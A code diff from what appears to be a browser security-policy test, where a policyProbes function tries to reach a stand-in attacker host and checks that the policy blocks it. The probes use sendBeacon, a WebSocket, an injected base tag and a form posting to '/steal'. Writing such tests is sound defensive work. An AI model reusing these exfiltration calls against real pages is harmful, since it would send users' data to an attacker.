@@ -521,7 +521,7 @@ async function policyProbes() {
     try { navigator.sendBeacon('https://attacker.invalid/beacon', 'x'); } catch { /* blocked */ }
     try { new WebSocket('wss://attacker.invalid/ws'); } catch { /* blocked */ }
     const base = document.createElement('base'); base.href = 'https://attacker.invalid/'; document.head.append(base);
-    const baseApplied = document.baseURI.startsWith('https://attacker.invalid');
+    const baseApplied = new URL(document.baseURI).origin === 'https://attacker.invalid';
     base.remove();
     const form = add(`<form action="https://attacker.invalid/steal" method="post" target="_self"><input name="x" value="y"></form>`).querySelector('form');
     try { form.requestSubmit(); } catch { /* blocked */ }
